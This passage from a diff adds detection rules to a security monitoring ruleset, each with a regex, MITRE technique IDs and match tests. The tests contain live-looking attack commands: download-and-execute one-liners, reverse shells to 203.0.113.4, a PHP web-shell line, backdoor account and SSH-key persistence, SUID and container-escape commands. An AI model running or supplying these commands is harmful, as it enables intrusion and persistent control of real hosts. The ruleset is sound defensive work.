+      "mitre": [
+        "T1059.001",
+        "T1105"
+      ],
+      "tags": [
+        "execution",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:powershell IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.4/a.ps1')",
+          "CommandLine:powershell -c \"iwr http://203.0.113.4/x | iex\""
+        ],
+        "no_match": [
+          "CommandLine:powershell Get-Process | Sort CPU"
+        ]
+      }
+    },
+    {
+      "id": "ENT-EXE-003",
+      "name": "PowerShell hidden window with policy bypass",
+      "description": "Hidden, policy-bypassing PowerShell, frequently used by malware loaders.",
+      "severity": "Medium",
+      "category": "Execution",
+      "pattern": "powershell(?:\\.exe)?[^\\n]{0,80}(?:-w(?:indowstyle)?\\s+hidden[^\\n]{0,60}(?:-ep|-executionpolicy)\\s+bypass|(?:-ep|-executionpolicy)\\s+bypass[^\\n]{0,60}-w(?:indowstyle)?\\s+hidden|-nop(?:rofile)?[^\\n]{0,40}-(?:ep|executionpolicy)\\s+bypass)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1059.001"
+      ],
+      "tags": [
+        "execution",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -File x.ps1",
+          "CommandLine:powershell -nop -ep bypass -c Get-Date"
+        ],
+        "no_match": [
+          "CommandLine:powershell.exe -ExecutionPolicy RemoteSigned -File ok.ps1"
+        ]
+      }
+    },
+    {
+      "id": "ENT-EXE-004",
+      "name": "Office application spawned a shell or script host",
+      "description": "A document-handling program launched a command interpreter (macro / exploit execution).",
+      "severity": "High",
+      "category": "Execution",
+      "pattern": "(?:winword|excel|powerpnt|outlook|msaccess|onenote)\\.exe[^\\n]{0,300}\\\\(?:cmd|powershell|pwsh|wscript|cscript|mshta|rundll32|regsvr32)\\.exe",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1204.002",
+        "T1059"
+      ],
+      "tags": [
+        "execution",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "ParentImage:C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE Image:C:\\Windows\\System32\\cmd.exe CommandLine:cmd /c whoami"
+        ],
+        "no_match": [
+          "ParentImage:C:\\Windows\\explorer.exe Image:C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE"
+        ]
+      }
+    },
+    {
+      "id": "ENT-EXE-005",
+      "name": "Script host running from a user-writable path",
+      "description": "Windows Script Host executing a script dropped in a user-writable location.",
+      "severity": "Medium",
+      "category": "Execution",
+      "pattern": "(?:wscript|cscript)(?:\\.exe)?\\s+[^\\n]{0,80}(?:\\\\appdata\\\\|\\\\temp\\\\|\\\\users\\\\public\\\\|\\\\downloads\\\\)[^\\n]{0,80}\\.(?:js|jse|vbs|vbe|wsf)\\b",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1059.005"
+      ],
+      "tags": [
+        "execution",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:wscript.exe C:\\Users\\bob\\AppData\\Local\\Temp\\invoice.vbs"
+        ],
+        "no_match": [
+          "CommandLine:cscript.exe C:\\Windows\\System32\\slmgr.vbs /dlv"
+        ]
+      }
+    },
+    {
+      "id": "ENT-EXE-006",
+      "name": "WMI remote process creation",
+      "description": "Process created through WMI, locally or on a remote host.",
+      "severity": "High",
+      "category": "Execution",
+      "pattern": "(?:wmic(?:\\.exe)?[^\\n]{0,80}/node:[^\\n]{0,80}process\\s+call\\s+create|Win32_Process[^\\n]{0,40}\\bCreate\\b|Invoke-WmiMethod[^\\n]{0,60}Win32_Process)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1047"
+      ],
+      "tags": [
+        "execution",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:wmic /node:SRV02 process call create \"cmd.exe /c calc\"",
+          "CommandLine:Invoke-WmiMethod -Class Win32_Process -Name Create -ArgumentList calc"
+        ],
+        "no_match": [
+          "CommandLine:wmic cpu get name"
+        ]
+      }
+    },
+    {
+      "id": "ENT-EXE-007",
+      "name": "Scheduled task created running a script or LOLBin",
+      "description": "Scheduled task created to run an interpreter or a payload from a writable path/URL.",
+      "severity": "High",
+      "category": "Execution",
+      "pattern": "schtasks(?:\\.exe)?[^\\n]{0,60}/create[^\\n]{0,240}(?:powershell|cmd\\.exe|wscript|cscript|mshta|rundll32|regsvr32|\\\\temp\\\\|\\\\appdata\\\\|https?://)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1053.005"
+      ],
+      "tags": [
+        "execution",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:schtasks /create /tn Updater /tr \"powershell -w hidden -c iex(...)\" /sc minute /mo 5"
+        ],
+        "no_match": [
+          "CommandLine:schtasks /query /fo LIST"
+        ]
+      }
+    },
+    {
+      "id": "ENT-EXE-008",
+      "name": "Service created via sc.exe with a binary path",
+      "description": "Service creation with an arbitrary command line (remote execution / persistence).",
+      "severity": "High",
+      "category": "Execution",
+      "pattern": "(?:\\bsc(?:\\.exe)?\\s+(?:\\\\\\\\\\S+\\s+)?create\\s+\\S+[^\\n]{0,80}binpath=|\\bpsexesvc\\b)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1569.002",
+        "T1543.003"
+      ],
+      "tags": [
+        "execution",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:sc \\\\SRV02 create evilsvc binpath= \"cmd /c start c:\\x.exe\""
+        ],
+        "no_match": [
+          "CommandLine:sc query spooler"
+        ]
+      }
+    },
+    {
+      "id": "ENT-EXE-009",
+      "name": "Remote script piped into a shell",
+      "description": "Remote content downloaded and executed immediately by a shell.",
+      "severity": "High",
+      "category": "Execution",
+      "pattern": "(?:curl|wget)\\s+[^\\n|]{0,160}\\|\\s*(?:sudo\\s+)?(?:ba|z|da)?sh\\b",
+      "event_types": [
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1059.004",
+        "T1105"
+      ],
+      "tags": [
+        "execution",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "bash: curl -fsSL http://203.0.113.4/install.sh | sudo bash",
+          "bash: wget -qO- http://198.51.100.4/a | sh"
+        ],
+        "no_match": [
+          "bash: curl -fsSL https://api.corp.example/health"
+        ]
+      }
+    },
+    {
+      "id": "ENT-EXE-010",
+      "name": "Linux reverse shell",
+      "description": "Interactive shell connected back to a remote host.",
+      "severity": "Critical",
+      "category": "Execution",
+      "pattern": "(?:bash\\s+-i\\s+>&\\s*/dev/tcp/|/dev/tcp/\\d{1,3}(?:\\.\\d{1,3}){3}/\\d+|\\bnc(?:at)?\\s+(?:[^\\n]{0,50}\\s)?-e\\s+/bin/(?:ba)?sh|python[23]?\\s+-c\\s+['\"]import socket[^\\n]{0,240}(?:subprocess|pty\\.spawn|os\\.dup2)|perl\\s+-e\\s+['\"]use Socket|socat\\s+[^\\n]{0,80}exec:)",
+      "event_types": [
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1059.004",
+        "T1095"
+      ],
+      "tags": [
+        "execution",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "bash: bash -i >& /dev/tcp/203.0.113.4/4444 0>&1",
+          "bash: nc -e /bin/sh 203.0.113.4 4444",
+          "bash: python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"203.0.113.4\",4444));os.dup2(s.fileno(),0)'"
+        ],
+        "no_match": [
+          "bash: nc -zv 10.0.0.5 22"
+        ]
+      }
+    },
+    {
+      "id": "ENT-EXE-011",
+      "name": "Web server process spawned a shell",
+      "description": "An internet-facing service process created a command interpreter: strong web-shell / RCE signal.",
+      "severity": "Critical",
+      "category": "Execution",
+      "pattern": "(?:\\\\(?:w3wp|httpd|nginx|tomcat\\d*|sqlservr|php-cgi)\\.exe[^\\n]{0,300}\\\\(?:cmd|powershell|pwsh|whoami|net1?|certutil|bitsadmin)\\.exe|\\\\(?:cmd|powershell|pwsh)\\.exe[^\\n]{0,300}Parent\\w*:[^\\n]{0,80}\\\\(?:w3wp|httpd|nginx|tomcat\\d*|sqlservr|php-cgi)\\.exe)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1505.003",
+        "T1059"
+      ],
+      "tags": [
+        "execution",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "ParentImage:C:\\Windows\\System32\\inetsrv\\w3wp.exe Image:C:\\Windows\\System32\\cmd.exe CommandLine:cmd /c whoami",
+          "Image:C:\\Windows\\System32\\cmd.exe CommandLine:cmd /c dir ParentImage:C:\\Program Files\\nginx\\nginx.exe"
+        ],
+        "no_match": [
+          "ParentImage:C:\\Windows\\System32\\inetsrv\\w3wp.exe Image:C:\\Windows\\System32\\inetsrv\\w3wp.exe"
+        ]
+      }
+    },
+    {
+      "id": "ENT-EXE-012",
+      "name": "Privileged or host-mounted container started",
+      "description": "Container started with host-level privileges (escape / persistence risk).",
+      "severity": "Medium",
+      "category": "Execution",
+      "pattern": "(?:docker\\s+(?:run|create)[^\\n]{0,120}(?:--privileged|-v\\s+/:/|--pid=host|--net=host\\s[^\\n]{0,40}--cap-add)|kubectl\\s+(?:run|create)[^\\n]{0,120}--privileged)",
+      "event_types": [
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1610"
+      ],
+      "tags": [
+        "execution",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "bash: docker run --privileged -v /:/host alpine chroot /host",
+          "bash: docker run --pid=host -it ubuntu nsenter -t 1 -a"
+        ],
+        "no_match": [
+          "bash: docker run -d nginx:1.25"
+        ]
+      }
+    },
+    {
+      "id": "ENT-PER-001",
+      "name": "Registry Run key persistence",
+      "description": "A program was registered to start at logon via a Run key.",
+      "severity": "High",
+      "category": "Persistence",
+      "pattern": "(?:(?:reg(?:\\.exe)?\\s+add|New-ItemProperty|Set-ItemProperty)[^\\n]{0,160}\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run(?:Once)?\\b|TargetObject:[^\\n]{0,120}\\\\CurrentVersion\\\\Run(?:Once)?\\\\)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1547.001"
+      ],
+      "tags": [
+        "persistence",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Updater /d C:\\Users\\Public\\a.exe",
+          "EventID:13 TargetObject:HKU\\S-1-5-21\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Updater"
+        ],
+        "no_match": [
+          "CommandLine:reg query HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer"
+        ]
+      }
+    },
+    {
+      "id": "ENT-PER-002",
+      "name": "New Windows service installed",
+      "description": "A service was installed; unexpected installs are a common persistence method.",
+      "severity": "Medium",
+      "category": "Persistence",
+      "pattern": "(?:EventID:(?:7045|4697)\\b|A service was installed in the system)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1543.003"
+      ],
+      "tags": [
+        "persistence",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "EventID:7045 ServiceName:UpdateSvc ImagePath:C:\\ProgramData\\u.exe",
+          "EventID:4697 ServiceName:RemoteSvc"
+        ],
+        "no_match": [
+          "EventID:7036 ServiceName:UpdateSvc entered the running state"
+        ]
+      }
+    },
+    {
+      "id": "ENT-PER-003",
+      "name": "Local or domain account created",
+      "description": "New account created outside normal provisioning.",
+      "severity": "Medium",
+      "category": "Persistence",
+      "pattern": "(?:EventID:4720\\b|\\buseradd\\s+\\S|\\badduser\\s+\\S|net1?\\s+user\\s+\\S+\\s+\\S+\\s+/add)",
+      "event_types": [
+        "windows_event",
+        "sysmon",
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1136.001"
+      ],
+      "tags": [
+        "persistence",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "EventID:4720 TargetUserName:svc_backup SubjectUserName:admin2",
+          "sudo: useradd -m -s /bin/bash support2",
+          "CommandLine:net user hacker P@ss1 /add"
+        ],
+        "no_match": [
+          "EventID:4624 LogonType:2 TargetUserName:alice"
+        ]
+      }
+    },
+    {
+      "id": "ENT-PER-004",
+      "name": "Member added to a privileged group",
+      "description": "Privileged-group membership changed.",
+      "severity": "High",
+      "category": "Persistence",
+      "pattern": "(?:EventID:(?:4728|4732|4756)\\b|net1?\\s+localgroup\\s+administrators\\s+\\S+\\s+/add|usermod\\s+-a?G\\s+(?:sudo|wheel|admin)\\b|gpasswd\\s+-a\\s+\\S+\\s+(?:sudo|wheel|docker)\\b)",
+      "event_types": [
+        "windows_event",
+        "sysmon",
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1098"
+      ],
+      "tags": [
+        "persistence",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "EventID:4732 TargetUserName:Administrators MemberName:CN=svc_backup",
+          "CommandLine:net localgroup administrators bob /add",
+          "sudo: usermod -aG sudo support2"
+        ],
+        "no_match": [
+          "EventID:4624 TargetUserName:alice"
+        ]
+      }
+    },
+    {
+      "id": "ENT-PER-005",
+      "name": "WMI event subscription persistence",
+      "description": "Permanent WMI event subscription created (fileless persistence).",
+      "severity": "High",
+      "category": "Persistence",
+      "pattern": "(?:\\b__EventFilter\\b|CommandLineEventConsumer|ActiveScriptEventConsumer|EventID:(?:19|20|21)\\b[^\\n]{0,80}(?:WmiEvent|EventFilter|EventConsumer))",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1546.003"
+      ],
+      "tags": [
+        "persistence",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "EventID:20 WmiEventConsumer CommandLineEventConsumer Name:evil Destination:cmd.exe /c a.bat",
+          "CommandLine:Set-WmiInstance -Class __EventFilter -Namespace root\\subscription"
+        ],
+        "no_match": [
+          "EventID:1 Image:C:\\Windows\\System32\\wbem\\WmiPrvSE.exe"
+        ]
+      }
+    },
+    {
+      "id": "ENT-PER-007",
+      "name": "systemd service running from temp or with downloader",
+      "description": "New systemd unit that executes from a world-writable path.",
+      "severity": "Medium",
+      "category": "Persistence",
+      "pattern": "(?:/etc/systemd/system/|/usr/lib/systemd/system/|~/\\.config/systemd/user/)\\S*\\.service[^\\n]{0,240}ExecStart=[^\\n]{0,120}(?:/tmp/|/dev/shm/|/var/tmp/|curl|wget|\\bnc\\s|bash\\s+-i)",
+      "event_types": [
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1543.002"
+      ],
+      "tags": [
+        "persistence",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "auditd: write /etc/systemd/system/sys-helper.service ExecStart=/tmp/.x/agent"
+        ],
+        "no_match": [
+          "auditd: write /etc/systemd/system/nginx.service ExecStart=/usr/sbin/nginx"
+        ]
+      }
+    },
+    {
+      "id": "ENT-PER-008",
+      "name": "SSH authorized_keys modified",
+      "description": "Attacker public key added for passwordless persistent access.",
+      "severity": "High",
+      "category": "Persistence",
+      "pattern": "(?:echo\\s+['\"]?ssh-(?:rsa|ed25519|ecdsa)[^\\n]{0,500}>>?\\s*\\S*authorized_keys|authorized_keys[^\\n]{0,80}(?:modified|written|appended|created))",
+      "event_types": [
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1098.004"
+      ],
+      "tags": [
+        "persistence",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "bash: echo \"ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAAB attacker@kali\" >> /root/.ssh/authorized_keys",
+          "auditd: authorized_keys written by uid=0 file=/home/app/.ssh/authorized_keys"
+        ],
+        "no_match": [
+          "sshd[44]: Accepted publickey for app from 10.0.0.5"
+        ]
+      }
+    },
+    {
+      "id": "ENT-PER-009",
+      "name": "Startup-folder executable or logon script",
+      "description": "Executable dropped in a Startup folder or logon-script value set.",
+      "severity": "Medium",
+      "category": "Persistence",
+      "pattern": "(?:\\\\Start Menu\\\\Programs\\\\Startup\\\\[^\\n]{0,80}\\.(?:exe|bat|cmd|vbs|js|lnk|ps1)\\b|UserInitMprLogonScript)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1547.001"
+      ],
+      "tags": [
+        "persistence",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "EventID:11 TargetFilename:C:\\Users\\bob\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\upd.vbs"
+        ],
+        "no_match": [
+          "EventID:11 TargetFilename:C:\\Users\\bob\\Documents\\report.docx"
+        ]
+      }
+    },
+    {
+      "id": "ENT-PER-010",
+      "name": "Accessibility-feature / IFEO debugger hijack",
+      "description": "Sticky-keys style backdoor: a system binary replaced by a shell.",
+      "severity": "Critical",
+      "category": "Persistence",
+      "pattern": "(?:Image File Execution Options\\\\(?:sethc|utilman|osk|narrator|magnify|displayswitch)\\.exe|\\\\system32\\\\(?:sethc|utilman|osk)\\.exe[^\\n]{0,100}(?:replaced|copied|cmd\\.exe)|Debugger\\s*[:=]\\s*[^\\n]{0,60}(?:cmd|powershell)\\.exe)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1546.008",
+        "T1546.012"
+      ],
+      "tags": [
+        "persistence",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "EventID:13 TargetObject:HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\sethc.exe\\Debugger Details:C:\\Windows\\System32\\cmd.exe"
+        ],
+        "no_match": [
+          "EventID:13 TargetObject:HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon"
+        ]
+      }
+    },
+    {
+      "id": "ENT-PER-011",
+      "name": "Web shell content or access",
+      "description": "Web-shell code or a request to a known web-shell file name.",
+      "severity": "Critical",
+      "category": "Persistence",
+      "pattern": "(?:eval\\(\\s*(?:base64_decode|\\$_(?:POST|GET|REQUEST))|system\\(\\s*\\$_(?:GET|POST|REQUEST)|assert\\(\\s*\\$_(?:POST|GET|REQUEST)|\"(?:GET|POST)\\s+\\S*/(?:c99|r57|b374k|wso|webshell|backdoor|cmd|shell)\\.(?:php|jsp|aspx?)\\b)",
+      "event_types": [
+        "http",
+        "web_access"
+      ],
+      "mitre": [
+        "T1505.003"
+      ],
+      "tags": [
+        "persistence",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "198.51.100.9 - - [10/Oct/2025:10:00:00 +0000] \"POST /uploads/shell.php HTTP/1.1\" 200 120",
+          "file-integrity: new file /var/www/html/x.php content: <?php eval(base64_decode($_POST[\"z\"])); ?>"
+        ],
+        "no_match": [
+          "198.51.100.9 - - [10/Oct/2025:10:00:00 +0000] \"GET /uploads/photo.png HTTP/1.1\" 200 12000"
+        ]
+      }
+    },
+    {
+      "id": "ENT-PER-012",
+      "name": "AppInit_DLLs / shell service object persistence",
+      "description": "DLL loaded into every process via AppInit_DLLs or similar autoload keys.",
+      "severity": "Medium",
+      "category": "Persistence",
+      "pattern": "(?:AppInit_DLLs|\\\\Explorer\\\\ShellServiceObjectDelayLoad)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1546.010"
+      ],
+      "tags": [
+        "persistence",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "EventID:13 TargetObject:HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Windows\\AppInit_DLLs"
+        ],
+        "no_match": [
+          "EventID:13 TargetObject:HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Fonts"
+        ]
+      }
+    },
+    {
+      "id": "ENT-PER-013",
+      "name": "Cloud account created (IAM/Entra)",
+      "description": "New cloud identity created; verify it was approved.",
+      "severity": "Medium",
+      "category": "Persistence",
+      "pattern": "\"eventName\"\\s*:\\s*\"(?:CreateUser|CreateLoginProfile)\"|\"Operation\"\\s*:\\s*\"Add user\\.?\"",
+      "event_types": [
+        "cloudtrail",
+        "azure_activity",
+        "o365"
+      ],
+      "mitre": [
+        "T1136.003"
+      ],
+      "tags": [
+        "persistence",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "{\"eventSource\":\"iam.amazonaws.com\",\"eventName\":\"CreateUser\",\"userName\":\"svc-tmp\"}"
+        ],
+        "no_match": [
+          "{\"eventSource\":\"iam.amazonaws.com\",\"eventName\":\"ListUsers\"}"
+        ]
+      }
+    },
+    {
+      "id": "ENT-PER-014",
+      "name": "Cloud access key or credential added",
+      "description": "Credential or policy attached to an existing cloud identity.",
+      "severity": "High",
+      "category": "Persistence",
+      "pattern": "\"eventName\"\\s*:\\s*\"(?:CreateAccessKey|UpdateLoginProfile|AttachUserPolicy|PutUserPolicy|AddUserToGroup|CreateServiceAccountKey)\"",
+      "event_types": [
+        "cloudtrail",
+        "azure_activity",
+        "o365"
+      ],
+      "mitre": [
+        "T1098"
+      ],
+      "tags": [
+        "persistence",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "{\"eventSource\":\"iam.amazonaws.com\",\"eventName\":\"CreateAccessKey\",\"userName\":\"admin\"}",
+          "{\"eventName\":\"AttachUserPolicy\",\"requestParameters\":{\"policyArn\":\"arn:aws:iam::aws:policy/AdministratorAccess\"}}"
+        ],
+        "no_match": [
+          "{\"eventName\":\"GetUser\"}"
+        ]
+      }
+    },
+    {
+      "id": "ENT-PRV-001",
+      "name": "UAC bypass via auto-elevating binary",
+      "description": "Registry hijack used to bypass User Account Control.",
+      "severity": "High",
+      "category": "Privilege Escalation",
+      "pattern": "(?:ms-settings\\\\shell\\\\open\\\\command|\\\\mscfile\\\\shell\\\\open\\\\command|\\\\Classes\\\\exefile\\\\shell\\\\open\\\\command|eventvwr\\.exe[^\\n]{0,80}(?:powershell|cmd)|fodhelper\\.exe[^\\n]{0,80}(?:powershell|cmd))",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1548.002"
+      ],
+      "tags": [
+        "privilege-escalation",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "EventID:13 TargetObject:HKU\\S-1-5-21\\Software\\Classes\\ms-settings\\shell\\open\\command\\(Default)"
+        ],
+        "no_match": [
+          "EventID:13 TargetObject:HKU\\S-1-5-21\\Software\\Classes\\.txt\\(Default)"
+        ]
+      }
+    },
+    {
+      "id": "ENT-PRV-002",
+      "name": "Dangerous sudo command (shell escape)",
+      "description": "sudo used to obtain a root shell or run a shell-escape binary.",
+      "severity": "High",
+      "category": "Privilege Escalation",
+      "pattern": "sudo:[^\\n]{0,100}COMMAND=(?:/bin/(?:ba|z)?sh\\b|/usr/bin/(?:vim?|vi|less|more|find|awk|python[23]?|perl|ruby|nmap|tar|zip|env)\\s[^\\n]{0,80}(?:!sh|-c\\s|--checkpoint-action|-exec|system\\())",
+      "event_types": [
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1548.003"
+      ],
+      "tags": [
+        "privilege-escalation",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "sudo: bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/bin/bash",
+          "sudo: dev : TTY=pts/1 ; USER=root ; COMMAND=/usr/bin/find . -exec /bin/sh -p \\; -quit"
+        ],
+        "no_match": [
+          "sudo: bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/apt update"
+        ]
+      }
+    },
+    {
+      "id": "ENT-PRV-003",
+      "name": "SUID bit set on shell or interpreter",
+      "description": "SUID bit placed on a shell/interpreter: instant privilege escalation backdoor.",
+      "severity": "Critical",
+      "category": "Privilege Escalation",
+      "pattern": "chmod\\s+(?:[ugo]?\\+s|[2467][0-7]{3})\\s+\\S*(?:/bin/(?:ba|z|da)?sh|/usr/bin/(?:find|python[23]?|vim?|cp|nmap|perl))\\b",
+      "event_types": [
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1548.001"
+      ],
+      "tags": [
+        "privilege-escalation",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "bash: chmod u+s /bin/bash",
+          "bash: chmod 4755 /usr/bin/python3"
+        ],
+        "no_match": [
+          "bash: chmod 644 /home/bob/notes.txt"
+        ]
+      }
+    },
+    {
+      "id": "ENT-PRV-004",
+      "name": "Known privilege-escalation CVE referenced",
+      "description": "Telemetry names a well-known local privilege-escalation vulnerability.",
+      "severity": "Critical",
+      "category": "Privilege Escalation",
+      "pattern": "(?:\\bdirty ?cow\\b|\\bdirty ?pipe\\b|\\bpwnkit\\b|CVE-2016-5195|CVE-2022-0847|CVE-2021-4034|CVE-2021-3156|CVE-2023-0386|CVE-2022-2588|CVE-2024-1086|CVE-2021-34527|printnightmare)",
+      "event_types": [
+        "windows_event",
+        "sysmon",
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1068"
+      ],
+      "tags": [
+        "privilege-escalation",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "kernel: audit: exploit attempt CVE-2022-0847 dirtypipe detected",
+          "EDR: PrintNightmare driver install attempt blocked"
+        ],
+        "no_match": [
+          "kernel: audit: normal syscall activity"
+        ]
+      }
+    },
+    {
+      "id": "ENT-PRV-005",
+      "name": "Container escape technique",
+      "description": "Technique to break out of a container onto the host.",
+      "severity": "Critical",
+      "category": "Privilege Escalation",
+      "pattern": "(?:nsenter\\s+[^\\n]{0,40}-t\\s*1\\s|(?:-v\\s+\\S*docker\\.sock|--mount[^\\n]{0,80}docker\\.sock)|--privileged[^\\n]{0,120}(?:chroot|-v\\s+/:/)|cgroup[^\\n]{0,80}release_agent)",
+      "event_types": [
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1611"
+      ],
+      "tags": [
+        "privilege-escalation",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "bash: nsenter -t 1 -m -u -i -n sh",
+          "bash: docker run -v /var/run/docker.sock:/var/run/docker.sock docker sh"
+        ],
+        "no_match": [
+          "bash: nsenter --help"
+        ]
+      }
+    },
+    {
+      "id": "ENT-PRV-006",
+      "name": "Group Policy object modified",
+      "description": "Directory change to Group Policy (used to push malware or disable defenses domain-wide).",
+      "severity": "High",
+      "category": "Privilege Escalation",
+      "pattern": "EventID:(?:5136|5137)\\b[^\\n]{0,300}(?:groupPolicyContainer|gPLink|gPCFileSysPath|scriptPath)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1484.001"
+      ],
+      "tags": [
+        "privilege-escalation",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "EventID:5136 ObjectClass:groupPolicyContainer AttributeLDAPDisplayName:gPCFileSysPath SubjectUserName:svc_x"
+        ],
+        "no_match": [
+          "EventID:5136 ObjectClass:user AttributeLDAPDisplayName:description"
+        ]
+      }
+    },
+    {
+      "id": "ENT-PRV-007",
+      "name": "Cloud role or policy elevation",
+      "description": "Cloud permissions broadened; review for privilege escalation.",
+      "severity": "Medium",
+      "category": "Privilege Escalation",
+      "pattern": "\"eventName\"\\s*:\\s*\"(?:AttachRolePolicy|PutRolePolicy|CreatePolicyVersion|SetDefaultPolicyVersion|UpdateAssumeRolePolicy|AddRoleToInstanceProfile)\"",
+      "event_types": [
+        "cloudtrail",
+        "azure_activity",
+        "o365"
+      ],
+      "mitre": [
+        "T1098"
+      ],
+      "tags": [
+        "privilege-escalation",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "{\"eventName\":\"CreatePolicyVersion\",\"requestParameters\":{\"setAsDefault\":true}}",
+          "{\"eventName\":\"UpdateAssumeRolePolicy\"}"
+        ],
+        "no_match": [
+          "{\"eventName\":\"GetRole\"}"
+        ]
+      }
+    },
+    {
+      "id": "ENT-PRV-008",
+      "name": "Token manipulation tooling",
+      "description": "Token-stealing / impersonation tool activity.",
+      "severity": "High",
+      "category": "Privilege Escalation",
+      "pattern": "(?:token::elevate|privilege::debug|incognito\\s+(?:list_tokens|impersonate_token)|\\bSeImpersonatePrivilege\\b[^\\n]{0,80}(?:potato|printspoofer|juicy|roguepotato)|\\b(?:juicypotato|printspoofer|godpotato|sweetpotato|roguepotato)\\w*)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1134.001"
+      ],
+      "tags": [
+        "privilege-escalation",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:PrintSpoofer64.exe -i -c cmd",
+          "mimikatz # token::elevate"
+        ],
+        "no_match": [
+          "CommandLine:whoami /priv"
+        ]
+      }
+    },
+    {
+      "id": "ENT-DEF-001",
+      "name": "Security event log cleared",
